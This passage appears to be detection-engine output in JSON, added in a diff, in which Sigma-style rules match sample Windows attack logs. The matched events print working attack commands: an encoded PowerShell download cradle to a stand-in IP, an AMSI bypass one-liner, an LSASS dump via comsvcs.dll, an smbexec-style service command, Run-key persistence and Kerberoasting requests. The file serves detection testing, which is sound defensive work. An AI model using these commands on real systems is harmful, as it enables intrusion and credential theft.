+      "last_seen": "2026-03-14T09:05:02.300000Z",
+      "rule": {
+        "id": "b0b9bee0-890a-47ec-bf60-0f5befc2275d",
+        "name": null,
+        "title": "PowerShell With Encoded Command",
+        "status": "stable",
+        "level": "medium",
+        "description": "PowerShell started with -EncodedCommand (or any unambiguous abbreviation of it). The\nwindash modifier also catches the /enc and en-dash variants attackers use to dodge\nnaive string matches.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.execution",
+          "attack.t1059.001",
+          "attack.defense_evasion",
+          "attack.t1027"
+        ],
+        "attack": [
+          "T1059.001",
+          "T1027"
+        ],
+        "references": [
+          "https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_powershell_exe"
+        ],
+        "falsepositives": [
+          "Management agents (SCCM, some RMM tools) that wrap scripts this way; tune with a filter"
+        ],
+        "path": "rules/windows/process_creation/proc_creation_powershell_encoded_command.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "CommandLine": "powershell  -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADYANgAvAGEALgBwAHMAMQAnACkA",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\alice",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "PowerShell.EXE"
+      },
+      "events": [
+        {
+          "EventID": 1,
+          "TimeCreated": "2026-03-14T09:05:02.300000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 3,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:05:02.300",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-00000000106C}",
+            "ProcessId": "4204",
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "FileVersion": "10.0.19041.1",
+            "Description": "-",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "PowerShell.EXE",
+            "CommandLine": "powershell  -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADYANgAvAGEALgBwAHMAMQAnACkA",
+            "CurrentDirectory": "C:\\Users\\alice\\",
+            "User": "CORP\\alice",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-000000000001}",
+            "LogonId": "0x3e7a21",
+            "TerminalSessionId": "1",
+            "IntegrityLevel": "Medium",
+            "Hashes": "SHA256=FE00059FFE00059FFE00059FFE00059FFE00059FFE00059FFE00059FFE00059F",
+            "ParentProcessGuid": "{5770385F-C22A-43E0-BF4C-00000000106B}",
+            "ParentProcessId": "4203",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "ParentCommandLine": "cmd.exe /c powershell -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADYANgAvAGEALgBwAHMAMQAnACkA",
+            "ParentUser": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:05:03.000000Z",
+      "last_seen": "2026-03-14T09:05:03.000000Z",
+      "rule": {
+        "id": "eb322dd0-b3f3-4d6d-a6f4-daa93a6e87aa",
+        "name": null,
+        "title": "PowerShell Download Cradle in Script Block",
+        "status": "test",
+        "level": "high",
+        "description": "Script block text that downloads content and executes it in memory.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.execution",
+          "attack.t1059.001",
+          "attack.command_and_control",
+          "attack.t1105"
+        ],
+        "attack": [
+          "T1059.001",
+          "T1105"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/powershell/powershell_script/posh_ps_download_cradle.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "ScriptBlockText": "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.66/a.ps1')"
+      },
+      "events": [
+        {
+          "EventID": 4104,
+          "TimeCreated": "2026-03-14T09:05:03.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Provider_Name": "Microsoft-Windows-PowerShell",
+          "EventRecordID": 1,
+          "EventData": {
+            "MessageNumber": "1",
+            "MessageTotal": "1",
+            "ScriptBlockText": "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.66/a.ps1')",
+            "ScriptBlockId": "{5770385F-C22A-43E0-BF4C-00000000004B}",
+            "Path": ""
+          },
+          "source": "samples/attack/WS01-PowerShell.evtx"
+        }
+      ]
+    },
+    {
+      "level": "medium",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:05:03.200000Z",
+      "last_seen": "2026-03-14T09:05:03.200000Z",
+      "rule": {
+        "id": "e8114521-7201-49f7-8f5b-889204cc7fbc",
+        "name": null,
+        "title": "DNS Query for Paste Site or Tunnelling Service",
+        "status": "experimental",
+        "level": "medium",
+        "description": "A process resolved a paste site or reverse-tunnel service domain often used for staging payloads or C2.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.command_and_control",
+          "attack.t1102",
+          "attack.t1572"
+        ],
+        "attack": [
+          "T1102",
+          "T1572"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/dns_query/dns_query_paste_and_tunnel_services.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "QueryName": "paste.ee"
+      },
+      "events": [
+        {
+          "EventID": 22,
+          "TimeCreated": "2026-03-14T09:05:03.200000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 4,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:05:03.200",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-000000000009}",
+            "ProcessId": "5120",
+            "QueryName": "paste.ee",
+            "QueryStatus": "0",
+            "QueryResults": "::ffff:203.0.113.44;",
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "User": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "medium",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:05:03.500000Z",
+      "last_seen": "2026-03-14T09:05:03.500000Z",
+      "rule": {
+        "id": "a6afd721-038d-4bf5-a482-83d402f8ec5b",
+        "name": null,
+        "title": "PowerShell Connects to a Public IP Address",
+        "status": "experimental",
+        "level": "medium",
+        "description": "A PowerShell process made an outbound connection to an address outside private, loopback and link-local ranges.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.command_and_control",
+          "attack.t1071.001",
+          "attack.execution",
+          "attack.t1059.001"
+        ],
+        "attack": [
+          "T1071.001",
+          "T1059.001"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/network_connection/net_connection_powershell_public_ip.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "DestinationIp": "198.51.100.66",
+        "DestinationPort": "80",
+        "Initiated": "true"
+      },
+      "events": [
+        {
+          "EventID": 3,
+          "TimeCreated": "2026-03-14T09:05:03.500000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 5,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:05:03.500",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-000000000009}",
+            "ProcessId": "5120",
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "User": "CORP\\alice",
+            "Protocol": "tcp",
+            "Initiated": "true",
+            "SourceIsIpv6": "false",
+            "SourceIp": "192.0.2.101",
+            "SourceHostname": "WS01.corp.example",
+            "SourcePort": "52001",
+            "SourcePortName": "-",
+            "DestinationIsIpv6": "false",
+            "DestinationIp": "198.51.100.66",
+            "DestinationHostname": "",
+            "DestinationPort": "80",
+            "DestinationPortName": "http"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:05:04.000000Z",
+      "last_seen": "2026-03-14T09:05:04.000000Z",
+      "rule": {
+        "id": "6918e545-6c56-4585-9513-e37f77e23147",
+        "name": null,
+        "title": "AMSI Bypass Attempt in PowerShell Script Block",
+        "status": "stable",
+        "level": "high",
+        "description": "Script block logging (4104) captured a known in-memory AMSI bypass.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.defense_evasion",
+          "attack.t1562.001"
+        ],
+        "attack": [
+          "T1562.001"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/powershell/powershell_script/posh_ps_amsi_bypass.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "ScriptBlockText": "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+      },
+      "events": [
+        {
+          "EventID": 4104,
+          "TimeCreated": "2026-03-14T09:05:04.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Provider_Name": "Microsoft-Windows-PowerShell",
+          "EventRecordID": 2,
+          "EventData": {
+            "MessageNumber": "1",
+            "MessageTotal": "1",
+            "ScriptBlockText": "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)",
+            "ScriptBlockId": "{5770385F-C22A-43E0-BF4C-000000000084}",
+            "Path": ""
+          },
+          "source": "samples/attack/WS01-PowerShell.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:07:00.000000Z",
+      "last_seen": "2026-03-14T09:07:00.000000Z",
+      "rule": {
+        "id": "dc97b470-3be1-44cb-bf6e-ac5873c9a6d0",
+        "name": null,
+        "title": "Run Key Points at a User-Writable or Script Path",
+        "status": "test",
+        "level": "high",
+        "description": "A Run or RunOnce value was set to a program in a user-writable folder or to a script host, a common persistence pattern.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.persistence",
+          "attack.t1547.001"
+        ],
+        "attack": [
+          "T1547.001"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/registry/registry_set_run_key_persistence.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "TargetObject": "HKU\\S-1-5-21-3623811015-3361044348-30300820-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveUpdate",
+        "Details": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\odu.exe",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "events": [
+        {
+          "EventID": 13,
+          "TimeCreated": "2026-03-14T09:07:00.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 6,
+          "EventData": {
+            "RuleName": "T1060,RunKey",
+            "EventType": "SetValue",
+            "UtcTime": "2026-03-14 09:07:00.000",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-000000000028}",
+            "ProcessId": "6100",
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "TargetObject": "HKU\\S-1-5-21-3623811015-3361044348-30300820-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveUpdate",
+            "Details": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\odu.exe",
+            "User": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "medium",
+      "kind": "correlation",
+      "first_seen": "2026-03-14T09:10:00.000000Z",
+      "last_seen": "2026-03-14T09:11:30.000000Z",
+      "rule": {
+        "id": "51e3a303-0af3-4148-9032-bc4981886347",
+        "name": null,
+        "title": "Discovery Burst - Several Recon Commands in a Short Time",
+        "status": "test",
+        "level": "medium",
+        "description": "The same user on the same host ran at least two different reconnaissance commands within 5 minutes.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.discovery",
+          "attack.t1033",
+          "attack.t1069.002",
+          "attack.t1482"
+        ],
+        "attack": [
+          "T1033",
+          "T1069.002",
+          "T1482"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/correlations/corr_discovery_burst.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 3,
+      "fields": {
+        "Computer": "WS01.corp.example",
+        "User": "CORP\\alice"
+      },
+      "correlation_type": "temporal",
+      "summary": "3 of 3 rules within 90s (window 5m)",
+      "events": [
+        {
+          "EventID": 1,
+          "TimeCreated": "2026-03-14T09:10:00.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 7,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:10:00.000",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-0000000010B0}",
+            "ProcessId": "4272",
+            "Image": "C:\\Windows\\System32\\whoami.exe",
+            "FileVersion": "10.0.19041.1",
+            "Description": "-",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "whoami.exe",
+            "CommandLine": "whoami /all",
+            "CurrentDirectory": "C:\\Users\\alice\\",
+            "User": "CORP\\alice",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-000000000001}",
+            "LogonId": "0x3e7a21",
+            "TerminalSessionId": "1",
+            "IntegrityLevel": "Medium",
+            "Hashes": "SHA256=301CCDC4301CCDC4301CCDC4301CCDC4301CCDC4301CCDC4301CCDC4301CCDC4",
+            "ParentProcessGuid": "{5770385F-C22A-43E0-BF4C-0000000010AF}",
+            "ParentProcessId": "4271",
+            "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentCommandLine": "powershell",
+            "ParentUser": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        },
+        {
+          "EventID": 1,
+          "TimeCreated": "2026-03-14T09:10:40.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 8,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:10:40.000",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-0000000010F4}",
+            "ProcessId": "4340",
+            "Image": "C:\\Windows\\System32\\net.exe",
+            "FileVersion": "10.0.19041.1",
+            "Description": "-",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "net.exe",
+            "CommandLine": "net group \"Domain Admins\" /domain",
+            "CurrentDirectory": "C:\\Users\\alice\\",
+            "User": "CORP\\alice",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-000000000001}",
+            "LogonId": "0x3e7a21",
+            "TerminalSessionId": "1",
+            "IntegrityLevel": "Medium",
+            "Hashes": "SHA256=47BC7A0D47BC7A0D47BC7A0D47BC7A0D47BC7A0D47BC7A0D47BC7A0D47BC7A0D",
+            "ParentProcessGuid": "{5770385F-C22A-43E0-BF4C-0000000010F3}",
+            "ParentProcessId": "4339",
+            "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentCommandLine": "powershell",
+            "ParentUser": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        },
+        {
+          "EventID": 1,
+          "TimeCreated": "2026-03-14T09:11:30.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 9,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:11:30.000",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-000000001138}",
+            "ProcessId": "4408",
+            "Image": "C:\\Windows\\System32\\nltest.exe",
+            "FileVersion": "10.0.19041.1",
+            "Description": "-",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "nltest.exe",
+            "CommandLine": "nltest /dclist:corp.example",
+            "CurrentDirectory": "C:\\Users\\alice\\",
+            "User": "CORP\\alice",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-000000000001}",
+            "LogonId": "0x3e7a21",
+            "TerminalSessionId": "1",
+            "IntegrityLevel": "Medium",
+            "Hashes": "SHA256=C2790F5CC2790F5CC2790F5CC2790F5CC2790F5CC2790F5CC2790F5CC2790F5C",
+            "ParentProcessGuid": "{5770385F-C22A-43E0-BF4C-000000001137}",
+            "ParentProcessId": "4407",
+            "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentCommandLine": "powershell",
+            "ParentUser": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "correlation",
+      "first_seen": "2026-03-14T09:12:00.000000Z",
+      "last_seen": "2026-03-14T09:12:03.000000Z",
+      "rule": {
+        "id": "8c602e32-286c-4051-b3dd-82514bccc150",
+        "name": null,
+        "title": "Kerberoasting - RC4 Tickets for Many SPNs",
+        "status": "test",
+        "level": "high",
+        "description": "One source requested RC4 service tickets for at least 3 different service accounts within 5 minutes.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.credential_access",
+          "attack.t1558.003"
+        ],
+        "attack": [
+          "T1558.003"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/correlations/corr_kerberoasting.yml"
+      },
+      "computers": [
+        "DC01.corp.example"
+      ],
+      "event_count": 4,
+      "fields": {
+        "IpAddress": "::ffff:192.0.2.101"
+      },
+      "correlation_type": "value_count",
+      "summary": "4 distinct ServiceName in 4 events within 3s (window 5m)",
+      "events": [
+        {
+          "EventID": 4769,
+          "TimeCreated": "2026-03-14T09:12:00.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 11,
+          "EventData": {
+            "TargetUserName": "alice@CORP.EXAMPLE",
+            "TargetDomainName": "CORP.EXAMPLE",
+            "ServiceName": "svc_sql",
+            "ServiceSid": "S-1-5-21-3623811015-3361044348-30300820-1201",
+            "TicketOptions": "0x40810000",
+            "TicketEncryptionType": "0x17",
+            "IpAddress": "::ffff:192.0.2.101",
+            "IpPort": "50123",
+            "Status": "0x0",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-00000000004D}",
+            "TransmittedServices": "-"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4769,
+          "TimeCreated": "2026-03-14T09:12:01.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 12,
+          "EventData": {
+            "TargetUserName": "alice@CORP.EXAMPLE",
+            "TargetDomainName": "CORP.EXAMPLE",
+            "ServiceName": "svc_web",
+            "ServiceSid": "S-1-5-21-3623811015-3361044348-30300820-1202",
+            "TicketOptions": "0x40810000",
+            "TicketEncryptionType": "0x17",
+            "IpAddress": "::ffff:192.0.2.101",
+            "IpPort": "50123",
+            "Status": "0x0",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-00000000004D}",
+            "TransmittedServices": "-"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4769,
+          "TimeCreated": "2026-03-14T09:12:02.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 13,
+          "EventData": {
+            "TargetUserName": "alice@CORP.EXAMPLE",
+            "TargetDomainName": "CORP.EXAMPLE",
+            "ServiceName": "svc_backup",
+            "ServiceSid": "S-1-5-21-3623811015-3361044348-30300820-1203",
+            "TicketOptions": "0x40810000",
+            "TicketEncryptionType": "0x17",
+            "IpAddress": "::ffff:192.0.2.101",
+            "IpPort": "50123",
+            "Status": "0x0",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-00000000004D}",
+            "TransmittedServices": "-"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4769,
+          "TimeCreated": "2026-03-14T09:12:03.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 14,
+          "EventData": {
+            "TargetUserName": "alice@CORP.EXAMPLE",
+            "TargetDomainName": "CORP.EXAMPLE",
+            "ServiceName": "svc_report",
+            "ServiceSid": "S-1-5-21-3623811015-3361044348-30300820-1204",
+            "TicketOptions": "0x40810000",
+            "TicketEncryptionType": "0x17",
+            "IpAddress": "::ffff:192.0.2.101",
+            "IpPort": "50123",
+            "Status": "0x0",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-00000000004D}",
+            "TransmittedServices": "-"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        }
+      ]
+    },
+    {
+      "level": "critical",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:15:00.000000Z",
+      "last_seen": "2026-03-14T09:15:00.000000Z",
+      "rule": {
+        "id": "beb294f6-4b84-4684-ab66-b5007768ec10",
+        "name": null,
+        "title": "LSASS Dump via comsvcs.dll MiniDump",
+        "status": "stable",
+        "level": "critical",
+        "description": "rundll32 calling the MiniDump export of comsvcs.dll, a living-off-the-land way to dump LSASS memory.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.credential_access",
+          "attack.t1003.001"
+        ],
+        "attack": [
+          "T1003.001"
+        ],
+        "references": [
+          "https://lolbas-project.github.io/lolbas/Libraries/comsvcs/"
+        ],
+        "falsepositives": [],
+        "path": "rules/windows/process_creation/proc_creation_comsvcs_minidump.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "CommandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 712 C:\\Users\\Public\\lsass.dmp full",
+        "User": "CORP\\alice"
+      },
+      "events": [
+        {
+          "EventID": 1,
+          "TimeCreated": "2026-03-14T09:15:00.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 10,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:15:00.000",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-00000000117C}",
+            "ProcessId": "4476",
+            "Image": "C:\\Windows\\System32\\rundll32.exe",
+            "FileVersion": "10.0.19041.1",
+            "Description": "-",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "rundll32.exe",
+            "CommandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 712 C:\\Users\\Public\\lsass.dmp full",
+            "CurrentDirectory": "C:\\Users\\alice\\",
+            "User": "CORP\\alice",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-000000000001}",
+            "LogonId": "0x3e7a21",
+            "TerminalSessionId": "1",
+            "IntegrityLevel": "High",
+            "Hashes": "SHA256=CCBF45F9CCBF45F9CCBF45F9CCBF45F9CCBF45F9CCBF45F9CCBF45F9CCBF45F9",
+            "ParentProcessGuid": "{5770385F-C22A-43E0-BF4C-00000000117B}",
+            "ParentProcessId": "4475",
+            "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentCommandLine": "powershell",
+            "ParentUser": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:15:01.000000Z",
+      "last_seen": "2026-03-14T09:15:01.000000Z",
+      "rule": {
+        "id": "e4e3399d-3489-408d-917b-a88ecad8dae6",
+        "name": null,
+        "title": "Suspicious Process Access to LSASS",
+        "status": "test",
+        "level": "high",
+        "description": "A process opened lsass.exe with an access mask that allows reading its memory\n(PROCESS_VM_READ), as Mimikatz, procdump and similar tools do. Security products\nand Windows components that legitimately do this are filtered out.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.credential_access",
+          "attack.t1003.001"
+        ],
+        "attack": [
+          "T1003.001"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/process_access/proc_access_lsass_suspicious_access.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "SourceImage": "C:\\Windows\\System32\\rundll32.exe",
+        "GrantedAccess": "0x1fffff",
+        "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|C:\\Windows\\System32\\KERNELBASE.dll+2c13e|UNKNOWN",
+        "TargetImage": "C:\\Windows\\system32\\lsass.exe"
+      },
+      "events": [
+        {
+          "EventID": 10,
+          "TimeCreated": "2026-03-14T09:15:01.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 11,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:15:01.000",
+            "SourceProcessGUID": "{5770385F-C22A-43E0-BF4C-00000000001F}",
+            "SourceProcessId": "6012",
+            "SourceThreadId": "6016",
+            "SourceImage": "C:\\Windows\\System32\\rundll32.exe",
+            "TargetProcessGUID": "{5770385F-C22A-43E0-BF4C-000000000002}",
+            "TargetProcessId": "712",
+            "TargetImage": "C:\\Windows\\system32\\lsass.exe",
+            "GrantedAccess": "0x1fffff",
+            "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|C:\\Windows\\System32\\KERNELBASE.dll+2c13e|UNKNOWN",
+            "SourceUser": "CORP\\alice",
+            "TargetUser": "NT AUTHORITY\\SYSTEM"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:20:00.000000Z",
+      "last_seen": "2026-03-14T09:20:00.000000Z",
+      "rule": {
+        "id": "8cdcc5fa-8341-434e-8b3e-2f6944c34310",
+        "name": null,
+        "title": "Service Installed That Runs a Shell or Lives in a Writable Path",
+        "status": "test",
+        "level": "high",
+        "description": "A new service (System 7045) whose binary path starts a command shell or points at\nADMIN$/Temp/Public. This is how PsExec-style tools and Impacket's smbexec run\ncommands remotely.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.lateral_movement",
+          "attack.t1569.002",
+          "attack.persistence",
+          "attack.t1543.003"
+        ],
+        "attack": [
+          "T1569.002",
+          "T1543.003"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/builtin/system/win_system_suspicious_service_install.yml"
+      },
+      "computers": [
+        "DC01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "ServiceName": "BTOBTO",
+        "ImagePath": "%COMSPEC% /Q /c echo cd ^> \\\\127.0.0.1\\C$\\__output 2^>^&1 > %TEMP%\\execute.bat & %COMSPEC% /Q /c %TEMP%\\execute.bat & del %TEMP%\\execute.bat",
+        "AccountName": "LocalSystem"
+      },
+      "events": [
+        {
+          "EventID": 7045,
+          "TimeCreated": "2026-03-14T09:20:00.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "System",
+          "Provider_Name": "Service Control Manager",
+          "EventRecordID": 1,
+          "EventData": {
+            "ServiceName": "BTOBTO",
+            "ImagePath": "%COMSPEC% /Q /c echo cd ^> \\\\127.0.0.1\\C$\\__output 2^>^&1 > %TEMP%\\execute.bat & %COMSPEC% /Q /c %TEMP%\\execute.bat & del %TEMP%\\execute.bat",
+            "ServiceType": "user mode service",
+            "StartType": "demand start",
+            "AccountName": "LocalSystem"
+          },
+          "source": "samples/attack/DC01-System.evtx"
+        }
+      ]
+    },
+    {
